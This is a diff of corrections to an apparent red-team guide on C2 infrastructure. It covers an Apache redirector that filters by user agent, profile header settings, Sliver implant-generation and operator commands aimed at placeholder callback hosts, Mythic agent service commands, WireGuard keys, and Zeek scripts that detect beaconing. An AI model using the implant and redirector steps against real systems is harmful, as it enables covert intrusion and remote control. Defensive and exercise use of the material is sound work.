@@ -1906,8 +1906,10 @@ SetEnvIf User-Agent "^ExerciseAgent/1\.0$" profile_ua
 SetEnvIf Request_URI "^/updates/" profile_path
 
 <Location "/updates/">
-    Require env profile_ua
-    Require env profile_path
+    <RequireAll>
+        Require env profile_ua
+        Require env profile_path
+    </RequireAll>
     ProxyPass "https://team-server.internal.invalid/updates/"
     ProxyPassReverse "https://team-server.internal.invalid/updates/"
 </Location>
@@ -3190,7 +3192,6 @@ across the profile's exchanges:
 http-config {
     set trust_x_forwarded_for "true";
     header "X-Frame-Options" "SAMEORIGIN";
-    header_remove "X-Powered-By";
 }
 ```
 
@@ -3205,9 +3206,14 @@ http-config {
   logs show target-side egress addresses instead of
   the redirector's.
 - `header` here adds a header to all responses.
-- `header_remove` strips a named header from
-  responses, used to remove defaults that would
-  contradict the profile's claimed server identity.
+- The profile language has no statement that
+  removes a response header; a header the claimed
+  server identity would not send is kept out by
+  not setting it, and a header added by another
+  layer is stripped at that layer — at the
+  redirector, for example, with the Apache
+  `Header unset` directive used in the redirector
+  deep dive.
 
 ### The https-certificate block
 
@@ -3561,6 +3567,7 @@ Starting the server binary in daemon mode, and,
 from the server console:
 
 ```text
+multiplayer
 new-operator --name operator-one --lhost 203.0.113.10
 ```
 
@@ -3642,7 +3649,7 @@ the transport and target:
 
 ```text
 generate --mtls 203.0.113.10:8888 --os windows --arch amd64 --format exe
-generate --http https://channel.example-operation.invalid --os linux --arch amd64 --format elf
+generate --http https://channel.example-operation.invalid --os linux --arch amd64 --format exe
 generate --dns channel.example-operation.invalid --os windows --arch amd64
 ```
 
@@ -3812,8 +3819,8 @@ sudo ./mythic-cli install folder ./mythic-agents/apollo
 And starting or stopping an installed service:
 
 ```bash
-sudo ./mythic-cli service start apollo
-sudo ./mythic-cli service list
+sudo ./mythic-cli start apollo
+sudo ./mythic-cli status
 ```
 
 Build discipline that follows from the tooling:
@@ -6260,8 +6267,8 @@ Key generation, with WireGuard's documented
 tooling:
 
 ```bash
-wg genkey | tee operator-one.key | wg pubkey > operator-one.pub
 umask 077
+wg genkey | tee operator-one.key | wg pubkey > operator-one.pub
 ```
 
 A server-side interface configuration,
@@ -6673,10 +6680,13 @@ export {
     const profile_agent = "ExerciseAgent/1.0";
 }
 
-event http_request(c: connection, method: string, original_URI: string,
-                   unescaped_URI: string, version: string)
+event http_all_headers(c: connection, is_orig: bool,
+                       hlist: mime_header_list)
     {
-    if ( unescaped_URI in ExerciseC2::profile_uris
+    if ( ! is_orig )
+        return;
+    if ( c$http$uri in ExerciseC2::profile_uris
+         && c$http?$user_agent
          && c$http$user_agent == ExerciseC2::profile_agent )
         {
         NOTICE([$note=ExerciseC2::Profile_Checkin,
@@ -6707,39 +6717,43 @@ export {
     const max_cv = 0.15;
 }
 
-global last_seen: table[addr, addr] of time &default=0.0;
-global intervals: table[addr, addr] of vector of double &default=vector();
+global last_seen: table[addr, addr] of time;
+global intervals: table[addr, addr] of vector of double;
 
 event connection_established(c: connection)
     {
-    local pair = [c$id$orig_h, c$id$resp_h];
+    local orig = c$id$orig_h;
+    local resp = c$id$resp_h;
     local now = network_time();
-    if ( last_seen[pair] != 0.0 )
+    if ( [orig, resp] in last_seen )
         {
-        local delta = interval_to_double(now - last_seen[pair]);
-        intervals[pair] += delta;
-        if ( |intervals[pair]| >= min_samples )
+        local delta = interval_to_double(now - last_seen[orig, resp]);
+        if ( [orig, resp] !in intervals )
+            intervals[orig, resp] = vector();
+        intervals[orig, resp][|intervals[orig, resp]|] = delta;
+        if ( |intervals[orig, resp]| >= min_samples )
             {
-            local n = |intervals[pair]|;
+            local samples = intervals[orig, resp];
+            local n = |samples|;
             local mean = 0.0;
-            for ( i in intervals[pair] )
-                mean += intervals[pair][i];
+            for ( i in samples )
+                mean += samples[i];
             mean = mean / n;
             local var_sum = 0.0;
-            for ( j in intervals[pair] )
-                var_sum += (intervals[pair][j] - mean) ^ 2;
+            for ( j in samples )
+                var_sum += (samples[j] - mean) ^ 2;
             local sd = sqrt(var_sum / n);
             if ( mean > 0 && sd / mean < max_cv )
                 {
                 NOTICE([$note=BeaconWatch::Regular_Intervals,
                         $conn=c,
                         $msg=fmt("Regular intervals to %s: mean %.1fs cv %.2f",
-                                 c$id$resp_h, mean, sd / mean)]);
+                                 resp, mean, sd / mean)]);
                 }
-            intervals[pair] = vector();
+            intervals[orig, resp] = vector();
             }
         }
-    last_seen[pair] = now;
+    last_seen[orig, resp] = now;
     }
 ```
 
